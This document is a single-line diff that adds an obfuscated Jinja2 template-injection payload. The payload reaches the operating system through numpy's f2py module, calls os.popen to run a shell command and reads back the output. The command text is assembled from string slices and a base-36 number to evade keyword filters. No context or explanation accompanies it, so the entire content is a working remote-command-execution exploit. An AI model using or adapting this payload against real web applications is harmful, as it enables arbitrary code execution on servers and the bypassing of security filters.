@@ -1,0 +1,1 @@
+{% set s = numpy.fix~numpy %}{{ numpy.f2py.os.popen(numpy.f2py.os.sep ~ s[10:13] ~ s[9:10] ~ numpy.base_repr(812077,36)).read() }}
